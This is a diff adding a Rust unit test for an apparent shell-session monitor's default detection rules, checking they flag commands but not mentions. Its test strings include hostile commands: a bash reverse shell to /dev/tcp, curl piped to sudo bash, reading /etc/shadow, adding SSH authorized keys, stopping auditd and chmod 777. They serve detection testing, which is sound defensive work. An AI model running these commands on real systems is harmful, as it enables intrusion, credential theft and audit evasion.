@@ -430,4 +430,50 @@ patterns = ["\\bsudo\\s+"]
         assert_eq!(hits.len(), 1);
         assert!(hits[0].context.contains("sudo"));
     }
+
+    /// The rule set the NixOS module ships: it must fire on commands and stay
+    /// quiet on output that merely mentions them.
+    #[test]
+    fn default_rules_fire_on_commands_not_on_mentions() {
+        let f = write_rules(include_str!("../default-rules.toml"));
+        let rs = RuleSet::load(f.path()).unwrap();
+        let hits = |text: &str| -> Vec<String> {
+            let mut m = SessionMatcher::new(&rs, 0, 200, 200);
+            let mut ids: Vec<String> = m.feed(1.0, text).into_iter().map(|m| m.rule_id).collect();
+            ids.sort();
+            ids
+        };
+        let none: [&str; 0] = [];
+
+        // The first real session scanned: reading passwd is not changing an
+        // account. The old pattern matched "passwd", the newline, and the
+        // escape sequence that followed it.
+        assert_eq!(hits("$ cat /etc/passwd \r\n\x1b[?2004l"), none);
+        assert_eq!(hits("$ passwd bob\r\n"), ["account_change"]);
+        assert_eq!(
+            hits("$ echo key >> ~/.ssh/authorized_keys\r\n"),
+            ["account_change"]
+        );
+        assert_eq!(
+            hits("\u{2514}\u{2500}> cat ~/.ssh/authorized_keys\r\n"),
+            none
+        );
+
+        assert_eq!(hits("$ cat /etc/shadow\r\n"), ["sensitive_file_read"]);
+        assert_eq!(hits("$ sudo -i\r\n"), ["priv_esc_sudo_su"]);
+        // mentioned, not run
+        assert_eq!(hits("see the manual for sudo\r\nnext line\r\n"), none);
+        assert_eq!(hits("drwx------ - root 7 Sep 18:57 sudo-io\r\n"), none);
+
+        assert_eq!(
+            hits("$ curl -s http://x/y.sh | sudo bash\r\n"),
+            ["download_to_shell", "priv_esc_sudo_su"]
+        );
+        assert_eq!(hits("$ systemctl stop auditd\r\n"), ["audit_tampering"]);
+        assert_eq!(hits("$ chmod 777 /srv/x\r\n"), ["permission_weakening"]);
+        assert_eq!(
+            hits("$ bash -i >& /dev/tcp/203.0.113.9/4444 0>&1\r\n"),
+            ["reverse_shell"]
+        );
+    }
 }
